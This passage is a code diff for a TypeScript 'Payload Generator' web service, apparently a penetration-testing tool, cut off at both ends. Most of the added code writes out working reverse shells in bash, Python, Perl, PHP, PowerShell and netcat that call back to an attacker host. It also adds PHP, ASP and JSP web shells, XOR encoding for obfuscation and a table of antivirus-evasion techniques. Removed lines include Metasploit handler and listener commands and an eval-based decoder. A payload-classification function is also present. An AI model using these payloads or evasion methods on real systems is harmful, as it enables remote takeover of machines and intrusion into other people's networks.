-    `msfvenom -p generic/shell_reverse_tcp LHOST=${host} LPORT=${port}`,
-    `# Use: msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD generic/shell_reverse_tcp; set LHOST ${host}; set LPORT ${port}; exploit'`
-  ];
-}
-
-// ============================================================================
-// ENCODING/OBFUSCATION FUNCTIONS (REAL IMPLEMENTATIONS)
-// ============================================================================
-
-/**
- * Base64 encode a payload
- */
-function base64Encode(payload: string): string {
-  try {
-    return btoa(payload);
-  } catch {
-    // Handle Unicode
-    return Buffer.from(payload).toString('base64');
+      return 0;
+    },
+    description: 'Double URL encoding, bypasses some WAF filters'
+  },
+  {
+    name: 'ROT13',
+    id: 'rot13',
+    encode: (data) => {
+      return data.replace(/[a-zA-Z]/g, (char) => {
+        const base = char <= 'Z' ? 65 : 97;
+        return String.fromCharCode((char.charCodeAt(0) - base + 13) % 26 + base);
+      });
+    },
+    decode: (data) => {
+      // ROT13 is its own inverse
+      return data.replace(/[a-zA-Z]/g, (char) => {
+        const base = char <= 'Z' ? 65 : 97;
+        return String.fromCharCode((char.charCodeAt(0) - base + 13) % 26 + base);
+      });
+    },
+    detect: (data) => {
+      // ROT13 preserves letter structure but changes letters
+      // Common words become gibberish
+      const commonWords = /\b(the|and|for|are|but|not|you|all|can|had|her|was|one|our|out|day|get|has|him|his|how|its|may|new|now|old|see|way|who|boy|did|got|let|put|say|she|too|use)\b/i;
+      const rot13Applied = data.replace(/[a-zA-Z]/g, (char) => {
+        const base = char <= 'Z' ? 65 : 97;
+        return String.fromCharCode((char.charCodeAt(0) - base + 13) % 26 + base);
+      });
+      
+      if (commonWords.test(rot13Applied)) return 80;
+      if (/[a-zA-Z]+/.test(data)) return 35; // Has text that might be rot13'd
+      return 5;
+    },
+    description: 'Letter rotation cipher, commonly used for simple obfuscation'
   }
-}
+];
 
 /**
- * Base64 decode
+ * Calculate Shannon entropy of a string
  */
-function base64Decode(encoded: string): string {
-  try {
-    return atob(encoded);
-  } catch {
-    return Buffer.from(encoded, 'base64').toString();
-  }
-}
-
-/**
- * Hex encode a payload
- */
-function hexEncode(payload: string): string {
-  return Buffer.from(payload).toString('hex');
-}
-
-/**
- * URL encode a payload
- */
-function urlEncode(payload: string): string {
-  return encodeURIComponent(payload);
-}
-
-/**
- * Double URL encode
- */
-function doubleUrlEncode(payload: string): string {
-  return encodeURIComponent(encodeURIComponent(payload));
-}
-
-/**
- * XOR encode a payload with a key
- */
-function xorEncode(payload: string, key: string | number): { encoded: string; decoder: string } {
-  const keyStr = String(key);
-  let encoded = '';
-  
-  for (let i = 0; i < payload.length; i++) {
-    const charCode = payload.charCodeAt(i) ^ keyStr.charCodeAt(i % keyStr.length);
-    encoded += charCode.toString(16).padStart(2, '0');
+function calculateEntropy(data: string): number {
+  const freq: Record<string, number> = {};
+  for (let i = 0; i < data.length; i++) {
+    const char = data[i];
+    freq[char] = (freq[char] || 0) + 1;
   }
   
-  // Generate decoder script
-  const decoder = `// XOR Decoder (Key: ${keyStr})
-function decodeXOR(hex, key) {
-  let result = '';
-  for(let i = 0; i < hex.length; i += 2) {
-    result += String.fromCharCode(parseInt(hex.substr(i, 2), 16) ^ key.charCodeAt(i/2 % key.length));
-  }
-  return result;
-}
-eval(decodeXOR("${encoded}", "${keyStr}"));`;
-  
-  return { encoded, decoder };
-}
-
-/**
- * Apply encoding to payload based on type
- */
-function applyEncoding(payload: string, encoding: string, xorKey?: string): string {
-  switch (encoding.toLowerCase()) {
-    case 'base64':
-      return base64Encode(payload);
-    case 'hex':
-      return hexEncode(payload);
-    case 'url':
-    case 'urlencode':
-      return urlEncode(payload);
-    case 'double-url':
-    case 'doubleurl':
-      return doubleUrlEncode(payload);
-    case 'xor':
-      if (!xorKey) throw new Error('XOR encoding requires an xorKey parameter');
-      return xorEncode(payload, xorKey).encoded;
-    default:
-      return payload;
-  }
-}
-
-// ============================================================================
-// LISTENER GENERATION COMMANDS
-// ============================================================================
-
-function generateListenerCommand(type: string, ip: string, port: string | number, ssl?: boolean): string {
-  const listeners: Record<string, (ip: string, port: string | number, ssl?: boolean) => string> = {
-    nc: (ip, port) => `nc -lvnp ${port}`,  // Netcat listener
-    ncat: (ip, port) => `ncat -lvnp ${port}`,  // Ncat listener
-    rlwrap_nc: (ip, port) => `rlwrap nc -lvnp ${port}`,  // Netcat with readline
-    socat: (ip, port) => `socat TCP-LISTEN:${port},reuseaddr,fork STDOUT`,  // Socat listener
-    pwntools: (ip, port) => `# Python pwntools\nfrom pwn import *\nl = listen(${port})\nl.wait_for_connection()\ninteractive(l)`,  // Pwntools
-    metasploit: (ip, port) => `# Metasploit handler\nmsfconsole -q -x 'use exploit/multi/handler; set PAYLOAD generic/shell_reverse_tcp; set LHOST ${ip}; set LPORT ${port}; set ExitOnSession false; exploit'`,  // MSF handler
-    powercat: (ip, port) => `# PowerShell PowerCat\npowercat -l -p ${port} -e cmd.exe`,  // PowerCat
-    openssl: (ip, port, ssl) => ssl ? `openssl s_server -quiet -accept ${port} -cert cert.pem -key key.pem` : ''
-  };
-  
-  return listeners[type]?.(ip, port, ssl) || `# Unknown listener type: ${type}`;
-}
-
-// ============================================================================
-// HTTP REQUEST HANDLER
-// ============================================================================
-
-const server = Bun.serve({
-  port: PORT,
-  async fetch(req: Request): Promise<Response> {
-    const url = new URL(req.url);
-    const path = url.pathname;
-    
-    // Run middleware pipeline
-    const pipelineResult = middleware.runPipeline(req);
-    if (!pipelineResult.continue) {
-      return pipelineResult.response!;
+  let entropy = 0;
+  for (const count of Object.values(freq)) {
+    const p = count / data.length;
+    if (p > 0) {
+      entropy -= p * Math.log2(p);
     }
-    
-    // Check authentication for non-health endpoints
-    if (path !== '/health' && path !== '/') {
-      const authResult = checkAuth(req);
-      if (!authResult.authorized) {
-        logger.warn('Unauthorized access attempt', { 
-          path, 
-          ip: req.headers.get('X-Forwarded-For') || 'unknown'
-        });
-        return middleware.createResponse(
-          { error: authResult.error, message: 'Authentication required for this endpoint' },
-          req,
-          { status: 401 }
-        );
+  }
+  
+  return entropy;
+}
+
+// ============================================================================
+// PAYLOAD GENERATORS - REAL IMPLEMENTATIONS
+// ============================================================================
+
+interface PayloadRequest {
+  type: string;
+  lhost?: string;
+  lport?: number;
+  rport?: number;
+  encoding?: string;
+  xorKey?: string;
+  additionalOptions?: Record<string, unknown>;
+}
+
+interface GeneratedPayload {
+  id: string;
+  type: string;
+  payload: string;
+  encodedPayload?: string;
+  encoding: string;
+  size: number;
+  encodedSize: number;
+  hash: string;
+  notes: string[];
+  warnings: string[];
+  timestamp: string;
+}
+
+/**
+ * Generate Bash Reverse Shell
+ */
+function generateBashReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  // Multiple variants for reliability
+  const variants = [
+    `bash -i >& /dev/tcp/${lhost}/${lport} 0>&1`,
+    `0<&196;exec 196<>/dev/tcp/${lhost}/${lport}; sh <&196 >&196 2>&196`,
+    `bash -c 'bash -i >& /dev/tcp/${lhost}/${lport} 0>&1'`,
+    `/bin/bash -i > /dev/tcp/${lhost}/${lport} 0<&1 2>&1`
+  ];
+  
+  let payload = variants[0];
+  const warnings: string[] = [];
+  const notes: string[] = [];
+  
+  notes.push('Requires /dev/tcp support (enabled by default in most Linux)');
+  notes.push('If /dev/tcp is not available, use the alternative variant');
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate Python Reverse Shell
+ */
+function generatePythonReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  const payload = `import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${lhost}",${lport}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])`;
+  
+  const notes: string[] = [
+    'Works on both Python 2 and Python 3',
+    'Creates full duplex shell with stdin/stdout/stderr redirection',
+    'Uses /bin/sh as shell (change to cmd.exe for Windows)'
+  ];
+  const warnings: string[] = [];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate Perl Reverse Shell
+ */
+function generatePerlReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  const payload = `perl -e 'use Socket;$i="${lhost}";$p=${lport};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'`;
+  
+  const notes: string[] = [
+    'Classic perl reverse shell from pentestmonkey',
+    'Reliable on most Unix systems with Perl installed'
+  ];
+  const warnings: string[] = [];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate PHP Reverse Shell
+ */
+function generatePHPReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  const payload = `<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/${lhost}/${lport} 0>&1'"); ?>`;
+  
+  const altPayload = `<?php $sock=fsockopen("${lhost}",${lport});exec("/bin/sh -i <&3 >&3 2>&3"); ?>`;
+  
+  const notes: string[] = [
+    'Requires PHP with exec() enabled (disabled by default in many configs)',
+    'Alternative uses fsockopen if exec is blocked',
+    'May need disable_functions bypass techniques'
+  ];
+  const warnings: string[] = [
+    'Many shared hosts disable exec(), system(), passthru()',
+    'Consider using web shell instead for persistent access'
+  ];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate PowerShell Reverse Shell
+ */
+function generatePowerShellReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  const payload = `$client = New-Object System.Net.Sockets.TCPClient('${lhost}',${lport});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`;
+  
+  const notes: string[] = [
+    'Interactive PowerShell session',
+    'Can be run with -EncodedCommand flag for additional encoding',
+    'Consider using NIMDA or other frameworks for AMSI bypass'
+  ];
+  const warnings: string[] = [
+    'PowerShell logging may capture this command',
+    'AMSI (Antimalware Scan Interface) may detect malicious scripts',
+    'Constrained Language Mode may block execution'
+  ];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate Netcat Reverse Shell
+ */
+function generateNcReverseShell(req: PayloadRequest): GeneratedPayload {
+  const lhost = req.lhost || '127.0.0.1';
+  const lport = req.lport || 4444;
+  
+  const variants = [
+    `nc -e /bin/sh ${lhost} ${lport}`,
+    `nc ${lhost} ${lport} -e /bin/bash`,
+    `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${lhost} ${lport}>/tmp/f`,
+    `${lhost} ${lport} 0</tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f`  // nc without -e
+  ];
+  
+  let payload = variants[0];
+  const notes: string[] = [
+    'Simplest and most reliable reverse shell',
+    'Variant 3 works even when nc lacks -e flag',
+    'Requires netcat (nc) installed on target'
+  ];
+  const warnings: string[] = [];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate Netcat Bind Shell
+ */
+function generateNcBindShell(req: PayloadRequest): GeneratedPayload {
+  const rport = req.rport || 4444;
+  
+  const payload = `nc -lp ${rport} -e /bin/sh`;
+  
+  const notes: string[] = [
+    'Listener binds on specified port on target',
+    'Attacker connects to target:IP:${rport}',
+    'Useful when inbound connections are blocked but outbound allowed'
+  ];
+  const warnings: string[] = [
+    'Anyone can connect to the bind port',
+    'Firewall must allow inbound connection to this port'
+  ];
+  
+  if (req.encoding) {
+    return applyEncoding(payload, req.type, req.encoding, req.xorKey, notes, warnings);
+  }
+  
+  return createPayloadResult(payload, req.type, 'none', notes, warnings);
+}
+
+/**
+ * Generate PHP Web Shell
+ */
+function generatePHPWebShell(_req: PayloadRequest): GeneratedPayload {
+  const payload = `<?php if(isset($_REQUEST['cmd'])){ echo "<pre>"; $cmd = ($_REQUEST['cmd']); system($cmd); echo "</pre>"; die; } ?>`;
+  
+  const notes: string[] = [
+    'Access via: file.php?cmd=command',
+    'Supports any system command',
+    'Consider adding password protection for OPSEC'
+  ];
+  const warnings: string[] = [
+    'Easily detected by signature-based scanners',
+    'Logs commands to web server access logs',
+    'May be caught by WAF rules'
+  ];
+  
+  return createPayloadResult(payload, 'webshell-php', 'none', notes, warnings);
+}
+
+/**
+ * Generate ASP.NET Web Shell
+ */
+function generateASPWebShell(_req: PayloadRequest): GeneratedPayload {
+  const payload = `<%@ Page Language="JScript" %><%eval(Request.Item["cmd"],"unsafe");%>`;
+  
+  const altPayload = `<%@ Page Language="C#" %><%@ Import Namespace="System.Diagnostics" %><script runat="server">void Page_Load(object sender, EventArgs e){Process.Start(Request.QueryString["cmd"]);}</script>`;
+  
+  const notes: string[] = [
+    'Access via: file.aspx?cmd=command',
+    'JScript version is more compact',
+    'C# version provides better error handling'
+  ];
+  const warnings: string[] = [
+    'Requires ASP.NET execution permissions',
+    'IIS logs will capture all requests'
+  ];
+  
+  return createPayloadResult(payload, 'webshell-asp', 'none', notes, warnings);
+}
+
+/**
+ * Generate JSP Web Shell
+ */
+function generateJSPWebShell(_req: PayloadRequest): GeneratedPayload {
+  const payload = `<%@ page import="java.util.*,java.io.*"%><html><body><form method='post'><textarea name='text'></textarea><input type='submit'></form><%if(request.getParameter("text")!=null){String cmd=request.getParameter("text");Process p=Runtime.getRuntime().exec(new String[]{"cmd","/c",cmd});BufferedReader br=new BufferedReader(new InputStreamReader(p.getInputStream()));String s;br.readLine();while((s=br.readLine())!=null){out.println(s);}p.destroy();}%></body></html>`;
+  
+  const notes: string[] = [
+    'JSP web shell with form interface',
+    'Executes OS commands via Runtime.exec()',
+    'Works on Apache Tomcat and other JSP containers'
+  ];
+  const warnings: string[] = [
+    'Requires JSP compilation permissions',
+    'Java Security Manager may block execution'
+  ];
+  
+  return createPayloadResult(payload, 'webshell-jsp', 'none', notes, warnings);
+}
+
+/**
+ * Apply encoding to payload
+ */
+function applyEncoding(
+  payload: string,
+  type: string,
+  encoding: string,
+  xorKey: string | undefined,
+  notes: string[],
+  warnings: string[]
+): GeneratedPayload {
+  const scheme = ENCODING_SCHEMES.find(e => e.id === encoding);
+  
+  if (!scheme) {
+    warnings.push(`Unknown encoding scheme: ${encoding}, returning unencoded`);
+    return createPayloadResult(payload, type, 'none', notes, warnings);
+  }
+  
+  let encodedPayload: string;
+  
+  if (encoding === 'xor') {
+    encodedPayload = scheme.encode(payload, xorKey || '\x42');
+    notes.push(`XOR encoding applied with key: ${xorKey || '\\x42'} (0x${(xorKey ? xorKey.charCodeAt(0) : 0x42).toString(16)})`);
+  } else {
+    encodedPayload = scheme.encode(payload);
+  }
+  
+  notes.push(`${scheme.name} encoding applied`);
+  
+  return {
+    id: generateId(),
+    type: type,
+    payload: payload,
+    encodedPayload: encodedPayload,
+    encoding: encoding,
+    size: new TextEncoder().encode(payload).length,
+    encodedSize: new TextEncoder().encode(encodedPayload).length,
+    hash: generateHash(payload),
+    notes: notes,
+    warnings: warnings,
+    timestamp: new Date().toISOString()
+  };
+}
+
+/**
+ * Create standard payload result
+ */
+function createPayloadResult(
+  payload: string,
+  type: string,
+  encoding: string,
+  notes: string[],
+  warnings: string[]
+): GeneratedPayload {
+  return {
+    id: generateId(),
+    type: type,
+    payload: payload,
+    encodedPayload: undefined,
+    encoding: encoding,
+    size: new TextEncoder().encode(payload).length,
+    encodedSize: 0,
+    hash: generateHash(payload),
+    notes: notes,
+    warnings: warnings,
+    timestamp: new Date().toISOString()
+  };
+}
+
+/**
+ * Generate unique ID
+ */
+function generateId(): string {
+  return `PL-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`;
+}
+
+/**
+ * Generate simple hash of payload
+ */
+function generateHash(data: string): string {
+  let hash = 0;
+  for (let i = 0; i < data.length; i++) {
+    const char = data.charCodeAt(i);
+    hash = ((hash << 5) - hash) + char;
+    hash = hash & hash; // Convert to 32bit integer
+  }
+  return Math.abs(hash).toString(16).padStart(8, '0');
+}
+
+// ============================================================================
+// DECODING & ANALYSIS FUNCTIONS
+// ============================================================================
+
+interface AnalysisResult {
+  inputType: string;
+  detectedEncodings: Array<{
+    scheme: string;
+    confidence: number;
+    decodedSample?: string;
+  }>;
+  classifiedAs: string;
+  payloadType?: PayloadType;
+  riskScore: number;
+  indicators: string[];
+  recommendations: string[];
+}
+
+/**
+ * Analyze and classify an unknown payload/string
+ */
+function analyzePayload(input: string): AnalysisResult {
+  const detectedEncodings: AnalysisResult['detectedEncodings'] = [];
+  const indicators: string[] = [];
+  
+  // Test all encoding schemes
+  for (const scheme of ENCODING_SCHEMES) {
+    const confidence = scheme.detect(input);
+    if (confidence > 20) {
+      let decodedSample: string | undefined;
+      try {
+        const decoded = scheme.decode(input.substring(0, Math.min(500, input.length)));
+        if (decoded && decoded.length > 0) {
+          decodedSample = decoded.substring(0, 100) + (decoded.length > 100 ? '...' : '');
+        }
+      } catch {}
+      
+      detectedEncodings.push({
+        scheme: scheme.name,
+        confidence,
+        decodedSample
+      });
+    }
+  }
+  
+  // Sort by confidence
+  detectedEncodings.sort((a, b) => b.confidence - a.confidence);
+  
+  // Classify payload type
+  let classifiedAs = 'unknown';
+  let payloadType: PayloadType | undefined;
+  const lowerInput = input.toLowerCase();
+  
+  // Check for specific payload patterns
+  if (lowerInput.includes('/dev/tcp') || lowerInput.includes('fsockopen')) {
+    classifiedAs = 'bash_reverse_shell';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'rev-bash');
+    indicators.push('Detected /dev/tcp pattern - bash reverse shell indicator');
+  } else if (lowerInput.includes('socket.socket') && lowerInput.includes('subprocess')) {
+    classifiedAs = 'python_reverse_shell';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'rev-python');
+    indicators.push('Detected Python socket+subprocess pattern');
+  } else if (lowerInput.includes('use socket') && lowerInput.includes('socket(')) {
+    classifiedAs = 'perl_reverse_shell';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'rev-perl');
+    indicators.push('Detected Perl socket pattern');
+  } else if ((lowerInput.includes('<?php') || lowerInput.includes('<%')) && 
+             (lowerInput.includes('system(') || lowerInput.includes('exec(') || lowerInput.includes('eval('))) {
+    classifiedAs = 'web_shell';
+    payloadType = PAYLOAD_TYPES.find(p => p.category === 'web_shell');
+    indicators.push('Detected web shell function calls');
+  } else if (lowerInput.includes('new-object') && lowerInput.includes('tcpclient')) {
+    classifiedAs = 'powershell_reverse_shell';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'rev-powershell');
+    indicators.push('Detected PowerShell TCP client pattern');
+  } else if (lowerInput.includes('nc ') || lowerInput.includes('netcat') || lowerInput.includes('mkfifo')) {
+    classifiedAs = 'netcat_payload';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'rev-nc');
+    indicators.push('Detected netcat usage pattern');
+  } else if (lowerInput.includes('runtime.getruntime') || lowerInput.includes('processbuilder')) {
+    classifiedAs = 'java_execution';
+    payloadType = PAYLOAD_TYPES.find(p => p.id === 'webshell-jsp');
+    indicators.push('Detected Java runtime execution pattern');
+  }
+  
+  // Additional indicator checks
+  if (lowerInput.includes('cmd.exe') || lowerInput.contains?.('/bin/sh') || lowerInput.contains?.('/bin/bash')) {
+    indicators.push('Shell invocation detected');
+  }
+  if (/\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/.test(lowerInput)) {
+    indicators.push('IP address found in payload');
+  }
+  if (/:?\d{4,5}/.test(lowerInput)) {
+    indicators.push('Port number pattern detected');
+  }
+  
+  // Calculate risk score
+  let riskScore = 0;
+  if (classifiedAs !== 'unknown') riskScore += 30;
+  if (detectedEncodings.length > 0) riskScore += 20;
+  if (indicators.some(i => i.includes('shell') || i.includes('execution'))) riskScore += 25;
+  if (detectedEncodings.some(e => e.confidence > 70)) riskScore += 15;
+  if (input.includes('eval(') || input.includes('base64_decode')) riskScore += 10;
+  
+  riskScore = Math.min(100, riskScore);
+  
+  // Generate recommendations
+  const recommendations: string[] = [];
+  if (riskScore >= 60) {
+    recommendations.push('High-risk payload detected - isolate and investigate source');
+    recommendations.push('Check threat intelligence for associated IOCs');
+  }
+  if (detectedEncodings.length > 0) {
+    recommendations.push(`Detected ${detectedEncodings.length} encoding layer(s) - fully decode before analysis`);
+  }
+  if (classifiedAs !== 'unknown') {
+    recommendations.push(`Classified as: ${classifiedAs} - review typical use cases and defenses`);
+  }
+  recommendations.push('Run payload through multiple antivirus engines for verification');
+  
+  return {
+    inputType: typeof input,
+    detectedEncodings,
+    classifiedAs,
+    payloadType,
+    riskScore,
+    indicators,
+    recommendations
+  };
+}
+
+// ============================================================================
+// AV EVASION TECHNIQUES DATABASE
+// ============================================================================
+
+interface AVEvasionTechnique {
+  name: string;
+  category: 'encoding' | 'encryption' | 'compilation' | 'runtime' | 'environment';
+  effectiveness: 'low' | 'medium' | 'high' | 'variable';
+  description: string;
+  implementation: string;
+  detectionMethod: string;
+  mitigation: string;
+}
+
+const AV_EVASION_TECHNIQUES: AVEvasionTechnique[] = [
+  {
+    name: 'Base64 Encoding',
+    category: 'encoding',
+    effectiveness: 'low',
+    description: 'Encode payload in base64 to avoid signature matching',
+    implementation: '[Convert]::FromBase64String("encoded_payload") | IEX',
+    detectionMethod: 'Signature detection of base64 decode followed by execution',
+    mitigation: 'Behavioral analysis, sandbox decoding'
+  },
+  {
+    name: 'XOR Obfuscation',
+    category: 'encoding',
+    effectiveness: 'medium',
+    description: 'XOR payload with key to break signatures',
+    implementation: 'Custom XOR loop in C/Assembly, decode at runtime',
+    detectionMethod: 'Entropy analysis, emulation-based decoding',
+    mitigation: 'Emulation in sandbox, heuristic scanning'
+  },
+  {
+    name: 'Encryption (AES/RSA)',
+    category: 'encryption',
+    effectiveness: 'high',
+    description: 'Encrypt payload with strong encryption',
+    implementation: 'AES-256 encrypted payload, key derived from environment',
+    detectionMethod: 'Difficult to detect statically, behavioral analysis needed',
+    mitigation: 'Runtime behavior monitoring, hooking crypto APIs'
+  },
+  {
+    name: 'Binary Compilation',
+    category: 'compilation',
+    effectiveness: 'high',
+    description: 'Compile script to native executable',
+    implementation: 'pyinstaller, nuitka, ps2exe, dotnet compilation',
+    detectionMethod: 'Packaged binary detection, signature of packers',
+    mitigation: 'Sandbox execution, unpacking analysis'
+  },
+  {
+    name: 'AMSI Bypass',
+    category: 'runtime',
+    effectiveness: 'variable',
+    description: 'Bypass Antimalware Scan Interface in PowerShell',
+    implementation: '[Ref].Assembly.Load("amsi.dll"); patch memory',
+    detectionMethod: 'AMSI tampering detection, ETW monitoring',
+    mitigation: 'Patch management, kernel-level AMSI protection'
+  },
+  {
+    name: 'Process Injection',
+    category: 'runtime',
+    effectiveness: 'high',
+    description: 'Inject payload into legitimate process',
+    implementation: 'CreateRemoteThread, APC injection, Process Hollowing',
+    detectionMethod: 'API hooking, cross-process memory monitoring',
+    mitigation: 'EDR with injection detection, credential protection'
+  },
+  {
+    name: 'Environment Keying',
+    category: 'environment',
+    effectiveness: 'medium',
+    description: 'Derive decryption key from target environment',
+    implementation: 'Use hostname, username, MAC address as part of key',
+    detectionMethod: 'Dynamic analysis with varied environment',
+    mitigation: 'Behavioral profiling regardless of environment'
+  },
+  {
+    name: 'Sleep/Timing Evasion',
+    category: 'runtime',
+    effectiveness: 'low',
+    description: 'Add delays to evade time-based sandbox analysis',
+    implementation: 'Long sleep before execution, check elapsed time',
+    detectionMethod: 'Time acceleration in sandboxes, snapshot analysis',
+    mitigation: 'Extended sandbox execution, API hooking on sleep'
+  },
+  {
+    name: 'User Interaction Check',
+    category: 'environment',
+    effectiveness: 'medium',
+    description: 'Require mouse clicks or keyboard activity',
+    implementation: 'GetAsyncKeyState, GetCursorPos checks',
+    detectionMethod: 'Simulate user interaction in sandbox',
+    mitigation: 'Automated interaction simulation'
+  },
+  {
+    name: 'Certificate Stealing',
+    category: 'compilation',
+    effectiveness: 'high',
+    description: 'Sign malware with legitimate certificate',
+    implementation: 'Steal or purchase legitimate code signing cert',
+    detectionMethod: 'Certificate revocation checking, reputation',
+    mitigation: 'Certificate transparency, revocation checks'
+  }
+];
+
+// ============================================================================
+// REQUEST HANDLERS
+// ============================================================================
+
+async function handleRequest(request: Request): Promise<Response> {
+  const url = new URL(request.url);
+  const path = url.pathname;
+  
+  logger.info(`${request.method} ${path}`);
+  
+  // Health check
+  if (path === '/health') {
+    return jsonResponse({ status: 'healthy', service: 'payload-generator', port: PORT });
+  }
+  
+  // Info endpoint
+  if (path === '/' || path === '/info') {
+    return jsonResponse({
+      service: 'SECURITI Payload Generator',
+      version: '2.0.0',
+      port: PORT,
+      description: 'Real payload generation framework for authorized security testing',
+      endpoints: {
+        'POST /api/generate': 'Generate a payload with specified options',
+        'POST /api/analyze': 'Analyze and classify an unknown payload',
+        'GET /api/types': 'List all available payload types',
+        'GET /api/encodings': 'List available encoding schemes',
+        'GET /api/evasion/techniques': 'List AV evasion techniques',
+        'POST /api/decode': 'Attempt to decode an encoded payload',
+        'GET /health': 'Health check'
+      },
+      stats: {
+        payloadTypes: PAYLOAD_TYPES.length,
+        encodingSchemes: ENCODING_SCHEMES.length,
+        evasionTechniques: AV_EVASION_TECHNIQUES.length
       }
+    });
+  }
+  
+  // List payload types
+  if (path === '/api/types') {
+    return jsonResponse({ types: PAYLOAD_TYPES });
+  }
+  
+  // List encodings
+  if (path === '/api/encodings') {
+    return jsonResponse({ encodings: ENCODING_SCHEMES.map(e => ({ id: e.id, name: e.name, description: e.description })) });
+  }
+  
+  // List evasion techniques
+  if (path === '/api/evasion/techniques') {
+    return jsonResponse({ techniques: AV_EVASION_TECHNIQUES });
+  }
+  
+  // Generate payload
+  if (path === '/api/generate' && request.method === 'POST') {
+    const auth = checkAuth(request);
+    if (!auth.authorized) {
+      return errorResponse(auth.error!, 401);
     }
     
     try {
-      // Health check
-      if (path === '/health' || path === '/') {
-        return middleware.createResponse({
-          status: 'ok',
-          service: 'SECURITI Payload Generator (REAL)',
-          version: '2.0.0-real',
-          port: PORT,
-          warning: '⚠️ This service generates REAL attack payloads. Authorized use only!',
-          endpoints: {
-            reverse_shell: 'POST /api/payload/reverse-shell',
-            web_shell: 'POST /api/payload/web-shell',
-            bind_shell: 'POST /api/payload/bind-shell',
-            meterpreter: 'POST /api/payload/meterpreter',
-            encode: 'POST /api/encode',
-            listener: 'POST /api/listener/generate'
-          }
-        }, req);
+      const body = await request.json() as PayloadRequest;
+      
+      if (!body.type) {
+        return errorResponse('Payload type is required', 400);
       }
       
-      // ==========================================
-      // REVERSE SHELL GENERATION
-      // ==========================================
-      if (path === '/api/payload/reverse-shell' && req.method === 'POST') {
-        const body: PayloadRequest = await req.json();
-        const { type, ip, port, encode, xorKey, shell } = body;
-        
-        if (!type || !ip || !port) {
-          return middleware.createResponse(
-            { error: 'Missing required fields: type, ip, port' },
-            req,
-            { status: 400 }
-          );
-        }
-        
-        const payloads = generateReverseShell(type, ip, port, shell);
-        
-        // Apply encoding if requested
-        let processedPayloads = payloads;
-        if (encode) {
-          processedPayloads = payloads.map(p => ({
-            original: p,
-            encoded: applyEncoding(p, encode, xorKey),
-            encoding: encode
-          }));
-        }
-        
-        // Log operation
-        operationLog.push({
-          timestamp: new Date().toISOString(),
-          operation: 'reverse_shell_generation',
-          ip: req.headers.get('X-Forwarded-For') || 'unknown',
-          payloadType: type,
-          success: true
-        });
-        
-        logger.audit('Reverse shell generated', {
-          action: 'GENERATE_REVERSE_SHELL',
-          resource: 'payload',
-          ip: req.headers.get('X-Forwarded-For'),
-          success: true,
-          details: { type, targetIp: ip, targetPort: port, encoding: encode }
-        });
-        
-        return middleware.createResponse({
-          success: true,
-          type,
-          target: { ip, port },
-          payloads: processedPayloads,
-          count: payloads.length,
-          warning: '⚠️ FOR AUTHORIZED SECURITY TESTING ONLY',
-          usage: `Run listener first: nc -lvnp ${port}`
-        }, req);
+      let result: GeneratedPayload;
+      
+      switch (body.type) {
+        case 'rev-bash':
+          result = generateBashReverseShell(body);
+          break;
+        case 'rev-python':
+          result = generatePythonReverseShell(body);
+          break;
+        case 'rev-perl':
+          result = generatePerlReverseShell(body);
+          break;
+        case 'rev-php':
+          result = generatePHPReverseShell(body);
+          break;
+        case 'rev-powershell':
+          result = generatePowerShellReverseShell(body);
+          break;
